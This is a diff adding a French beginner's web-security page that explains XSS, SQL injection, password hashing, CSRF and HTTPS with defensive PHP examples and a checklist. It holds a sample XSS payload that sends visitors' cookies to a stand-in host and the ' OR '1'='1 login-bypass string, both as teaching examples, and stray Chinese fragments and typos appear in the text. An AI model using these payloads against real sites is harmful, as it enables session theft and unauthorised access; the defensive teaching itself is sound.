@@ -1,0 +1,353 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>🔴 SÉCURITÉ - Guide Web Dev</title>
+    <link rel="stylesheet" href="style.css">
+    <style>
+        .security-alert {
+            background: linear-gradient(135deg, #dc2626 0%, #b91c1c 100%) !important;
+            color: white !important;
+            padding: 40px !important;
+            border-radius: 12px !important;
+            margin: 30px 0 !important;
+            text-align: center !important;
+            border: none !important;
+        }
+        .security-alert h2, .security-alert h3, .security-alert p {
+            color: white !important;
+        }
+        .security-alert a {
+            color: #fef08a !important;
+            text-decoration: underline !important;
+        }
+    </style>
+</head>
+<body>
+    <!-- Navigation -->
+    <nav class="navbar">
+        <div class="nav-container">
+            <a href="index.html" class="logo">🚀 GuideWebDev</a>
+            <ul class="nav-links">
+                <li><a href="index.html">Accueil</a></li>
+                <li><a href="html-css.html">HTML/CSS</a></li>
+                <li><a href="php.html">PHP</a></li>
+                <li><a href="git.html">Git</a></li>
+                <li><a href="hebergement.html">Hébergement</a></li>
+                <li><a href="ia.html">🤖 IA</a></li>
+                <li><a href="securite.html" class="danger-link active">🔴 Sécurité</a></li>
+                <li><a href="seo.html">SEO</a></li>
+                <li><a href="prix.html">💰 Prix</a></li>
+                <li><a href="exemples.html">📸 Exemples</a></li>
+                <li><a href="contact.html">📱 Contact</a></li>
+            </ul>
+            <div class="hamburger"><span></span><span></span><span></span></div>
+        </div>
+    </nav>
+
+    <!-- Breadcrumb -->
+    <div class="breadcrumb" style="background: #fef2f2;">
+        <a href="index.html">Accueil</a> <span>›</span> <strong style="color: #dc2626;">🔴 Sécurité</strong>
+    </div>
+
+    <!-- Header -->
+    <header class="page-header" style="background: linear-gradient(135deg, #dc2626 0%, #991b1b 100%);">
+        <h1>🔴 SÉCURITÉ - TRÈS IMPORTANT</h1>
+        <p>Cette section peut vous éviter des procès et des amendes !</p>
+    </header>
+
+    <main class="container">
+        <!-- ALERTE CRITIQUE -->
+        <div class="security-alert">
+            <h2>⚠️ ALERTE CRITIQUE - À LIRE ABSOLUMENT !</h2>
+            <p style="font-size: 1.2rem; margin: 20px 0;">Si vous faites des <strong>erreurs de sécurité</strong> sur un site commercial :</p>
+            <ul style="text-align: left; display: inline-block; font-size: 1.1rem;">
+                <li>❌ Vous pouvez avoir des <strong>PROCÈS</strong></li>
+                <li>❌ Vous pouvez avoir des <strong>AMENDES</strong> (jusqu'à 4% du CA mondial !)</li>
+                <li>❌ Votre CLIENT peut avoir des problèmes avec la <strong>CNIL</strong></li>
+                <li>❌ Vous pouvez être <strong>responsable pénalement</strong></li>
+            </ul>
+            <p style="font-size: 1.5rem; font-weight: bold; margin-top: 30px; color: #fef08a !important;">
+                🚨 SI TU AS UN DOUTE : <a href="contact.html">CONTACTEZ-MOI !</a> 🚨
+            </p>
+        </div>
+
+        <!-- Introduction -->
+        <section class="content-section">
+            <h2>1. Pourquoi la Sécurité est Importante ?</h2>
+            <p>Un site web non sécurisé peut être piraté, et si ce site appartient à un client :</p>
+            <ul>
+                <li>Les données des clients peuvent être volées</li>
+                <li>Le site peut être transformé pour pirates d'autres personnes</li>
+                <li>Votre réputation professionnelle est détruite</li>
+                <li>Vous pouvez avoir des problèmes légaux</li>
+            </ul>
+            
+            <div class="danger-box">
+                <h4>🚨 Rappel</h4>
+                <p>Vous vendez un <strong>service professionnel</strong>. Vos clients vous font confiance. Ne trahissez pas cette confiance!</p>
+            </div>
+        </section>
+
+        <!-- XSS -->
+        <section class="content-section">
+            <h2>2. 🔴 XSS (Cross-Site Scripting)</h2>
+            <p>C'est quand un <strong>pirate injecte du JavaScript malveillant</strong> dans votre site.</p>
+            
+            <h3>Exemple d'attaque :</h3>
+            <div class="code-block">
+                <pre><code>&lt;!-- Un pirate écrit ceci dans un formulaire --&gt;
+&lt;script&gt;document.location='https://pirate.com?cookie='+document.cookie&lt;/script&gt;
+
+&lt;!-- Ce script vole les cookies des visiteurs! --&gt;</code></pre>
+            </div>
+
+            <h3>Comment se protéger :</h3>
+            <div class="code-block">
+                <pre><code>&lt;?php
+// TOUJOURS utiliser htmlspecialchars() !
+$donnee = htmlspecialchars($_POST["donnee"], ENT_QUOTES, 'UTF-8');
+echo $donnee;
+?&gt;</code></pre>
+            </div>
+
+            <div class="danger-box">
+                <h4>🚨 RÈGLE D'OR</h4>
+                <p><code>htmlspecialchars()</code> est <strong>OBLIGATOIRE</strong> sur TOUTES les données utilisateur!</p>
+            </div>
+        </section>
+
+        <!-- Injection SQL -->
+        <section class="content-section">
+            <h2>3. 🔴 Injection SQL</h2>
+            <p>C'est quand un pirate injecte du <strong>SQL</strong> pour voler votre base de données.</p>
+            
+            <h3>Exemple d'attaque :</h3>
+            <div class="code-block">
+                <pre><code>--输入不良 dans un champ login:
+' OR '1'='1
+
+--Cela peut contourner l'authentification et donner acces admin!</code></pre>
+            </div>
+
+            <h3>Comment se protéger :</h3>
+            <div class="code-block">
+                <pre><code>&lt;?php
+// Mauvais: NE PLUS FAIRE CA!
+$req = "SELECT * FROM users WHERE email='$email'"; // ❌ DANGEREUX!
+
+// Bon: REQUÊTES PARAMÉTRISÉES (Prepared Statements)
+$stmt = $pdo-&gt;prepare("SELECT * FROM users WHERE email = :email");
+$stmt-&gt;execute(['email' =&gt; $email]);
+$user = $stmt-&gt;fetch();
+?&gt;</code></pre>
+            </div>
+
+            <div class="danger-box">
+                <h4>🚨 RÈGLE D'OR</h4>
+                <p><strong>TOUJOURS</strong> utiliser des requêtes paramétrisées! Pas d'exception!</p>
+            </div>
+        </section>
+
+        <!-- Mots de passe -->
+        <section class="content-section">
+            <h2>4. 🔴 Mots de Passe Faibles</h2>
+            <p>Les mots de passe常见类型: "123456", "password", "admin" sont piratés en 1 seconde!</p>
+            
+            <h3>Comment properly hasher :</h3>
+            <div class="code-block">
+                <pre><code>&lt;?php
+// Hasher un mot de passe
+$hash = password_hash($mot_de_passe, PASSWORD_DEFAULT);
+
+// Vérifier un mot de passe
+if (password_verify($mot_de_passe, $hash)) {
+    // Connexion réussie !
+} else {
+    // Mot de passe incorrect
+}
+?&gt;</code></pre>
+            </div>
+
+            <h3>Règles de sécurité :</h3>
+            <ul class="success-list">
+                <li>Minimum 12 caractères</li>
+                <li>Mélange de majuscules, minuscules, chiffres, symboles</li>
+                <li>Pas de mots du dictionnaire</li>
+                <li>Different mot de passe pour chaque service</li>
+                <li>Utiliser un gestionnaire de mots de passe</li>
+            </ul>
+        </section>
+
+        <!-- CSRF -->
+        <section class="content-section">
+            <h2>5. 🔴 CSRF (Cross-Site Request Forgery)</h2>
+            <p>C'est quand un pirate soumet un formulaire à votre insu.</p>
+            
+            <h3>Comment se protéger :</h3>
+            <div class="code-block">
+                <pre><code>&lt;?php
+session_start();
+
+// Générer un token anti-CSRF
+if (empty($_SESSION['csrf_token'])) {
+    $_SESSION['csrf_token'] = bin2hex(random_bytes(32));
+}
+
+// Dans ton formulaire:
+?&gt;
+&lt;input type="hidden" name="csrf_token" value="&lt;?php echo $_SESSION['csrf_token']; ?&gt;"&gt;
+
+&lt;?php
+// Lors de la soumission:
+if (!hash_equals($_SESSION['csrf_token'], $_POST['csrf_token'])) {
+    die("Erreur de sécurité!");
+}
+?&gt;</code></pre>
+            </div>
+        </section>
+
+        <!-- HTTPS -->
+        <section class="content-section">
+            <h2>6. 🔴 HTTPS (SSL)</h2>
+            <p><strong>HTTPS est OBLIGATOIRE</strong> pour tout site commercial!</p>
+            
+            <h3>Pourquoi :</h3>
+            <ul>
+                <li>Chiffrement des données</li>
+                <li>Authentification du site</li>
+                <li>Meilleur référencement Google</li>
+                <li>Obligatoire pour les paiements</li>
+            </ul>
+
+            <h3>Comment avoir HTTPS :</h3>
+            <ul class="success-list">
+                <li><strong>Infomaniak</strong> : SSL gratuit inclus</li>
+                <li><strong>OVH</strong> : SSL gratuit avec Let's Encrypt</li>
+                <li><strong>InfinityFree</strong> : ❌ Pas de SSL (danger!)</li>
+            </ul>
+        </section>
+
+        <!-- Checklist -->
+        <section class="checklist">
+            <h3>✅ Checklist Sécurité OBLIGATOIRE :</h3>
+            
+            <div class="checklist-item">
+                <span class="priority priority-critical">🚨 CRITICAL</span>
+                <span>Utiliser HTTPS (SSL)</span>
+            </div>
+            
+            <div class="checklist-item">
+                <span class="priority priority-critical">🚨 CRITICAL</span>
+                <span>htmlspecialchars() sur toutes les données utilisateur</span>
+            </div>
+            
+            <div class="checklist-item">
+                <span class="priority priority-critical">🚨 CRITICAL</span>
+                <span>Requêtes paramétrisées (PDO prepare)</span>
+            </div>
+            
+            <div class="checklist-item">
+                <span class="priority priority-critical">🚨 CRITICAL</span>
+                <span>Mots de passe hashés avec password_hash()</span>
+            </div>
+            
+            <div class="checklist-item">
+                <span class="priority priority-high">⚠️ HAUTE</span>
+                <span>Tokens CSRF sur les formulaires</span>
+            </div>
+            
+            <div class="checklist-item">
+                <span class="priority priority-high">⚠️ HAUTE</span>
+                <span>Validation des formulaires côté serveur</span>
+            </div>
+            
+            <div class="checklist-item">
+                <span class="priority priority-high">⚠️ HAUTE</span>
+                <span>Mettre à jour PHP régulièrement</span>
+            </div>
+            
+            <div class="checklist-item">
+                <span class="priority priority-medium">📋 MOYENNE</span>
+                <span>Sauvegarder souvent le site</span>
+            </div>
+            
+            <div class="checklist-item">
+                <span class="priority priority-medium">📋 MOYENNE</span>
+                <span>Logs d'erreurs sécurisés</span>
+            </div>
+        </section>
+
+        <!-- Ce qui peut arriver -->
+        <section class="content-section">
+            <h2>7. Ce qui peut arriver si vous neFaites pas attention</h2>
+            
+            <div class="warning-block">
+                <h4>📖 Scénario : TU Ne Fais Pas Attention</h4>
+                <ol>
+                    <li>🦹 Pirate injecte du code sur ton site</li>
+                    <li>💳 Il vole les données clients (emails, mots de passe)</li>
+                    <li>🔄 Il redirige ton domaine vers son site pirate</li>
+                    <li>😱 Tes clients se font avoir</li>
+                    <li>⚖️ Tu as un <strong>PROCÈS</strong></li>
+                    <li>💰 Tu payes une <strong>AMENDE</strong> (jusqu'à 4% du CA!)</li>
+                    <li>👨‍⚖️ Ton client te poursuivre</li>
+                    <li>📋 Tu as une mention au <strong>CASIER</strong></li>
+                    <li>🚫 Tu ne peux Plus exercer ce métier</li>
+                </ol>
+            </div>
+        </section>
+
+        <!-- Ressources -->
+        <section class="content-section">
+            <h2>8. Ressources pour aller plus loin</h2>
+            
+            <ul>
+                <li><strong>OWASP</strong> (owasp.org) - Top 10 des vulnérabilités</li>
+                <li><strong>CNIL</strong> (cnil.fr) - RGPD</li>
+                <li><strong>Mozilla Security Guidelines</strong></li>
+                <li><strong>PHP The Right Way</strong> (phptherightway.com)</li>
+            </ul>
+
+            <div class="info-box">
+                <h4>💡 Mon conseil</h4>
+                <p>Si tu débutes en sécurité, fournis un site simple (HTML/CSSonly) jusqu'à ce que tu maîtrises ces concepts. Un mauvais site sécurisévalide mieux qu'un site dynamique non sécurisé!</p>
+            </div>
+        </section>
+
+        <!-- Navigation -->
+        <div class="page-nav">
+            <a href="ia.html">← 🤖 IA</a>
+            <a href="seo.html">SEO - Être trouvé sur Google →</a>
+        </div>
+    </main>
+
+    <!-- Footer -->
+    <footer>
+        <div class="footer-content">
+            <div class="footer-section">
+                <h3>Guide Web Dev</h3>
+                <p>La sécurité n'est pas une option!</p>
+            </div>
+            <div class="footer-section">
+                <h3>Liens Rapides</h3>
+                <ul>
+                    <li><a href="index.html">Accueil</a></li>
+                    <li><a href="contact.html">Me contacter</a></li>
+                </ul>
+            </div>
+            <div class="footer-section">
+                <h3>UNE QUESTION ?</h3>
+                <p>N'hésite pas à me contacter si tu as un doubt!</p>
+                <a href="contact.html" class="btn btn-danger">Me Contacter</a>
+            </div>
+        </div>
+        <div class="footer-bottom">
+            <p>© 2026 Guide Web Dev - La sécurité first!</p>
+        </div>
+    </footer>
+
+    <script src="script.js"></script>
+</body>
+</html>
